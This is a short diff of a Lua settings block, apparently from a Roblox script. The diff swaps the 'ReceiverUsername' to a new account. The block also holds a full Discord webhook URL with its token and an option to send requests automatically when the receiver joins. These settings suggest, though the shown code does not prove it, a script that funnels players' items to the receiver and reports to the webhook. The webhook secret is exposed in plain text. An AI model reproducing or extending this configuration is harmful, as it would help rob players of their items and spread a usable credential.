@@ -5,7 +5,7 @@
 
 local SETTINGS = {
 	WebhookURL = "https://discord.com/api/webhooks/1587848883235594255/KIDUR6Bv0thlTBH9If4QCWdQU8vP438R-fd7P9f1txweS5eSPhuI8CHH_wo2tk2FL-Ir",
-	ReceiverUsername = "Husshusshusshussto",
+	ReceiverUsername = "Ineedforlv",
 	ReceiverUserId = 0, -- Recommandé : mets ton vrai UserId Roblox pour une sécurité maximale
 
 	AutoRequestWhenReceiverJoins = true,
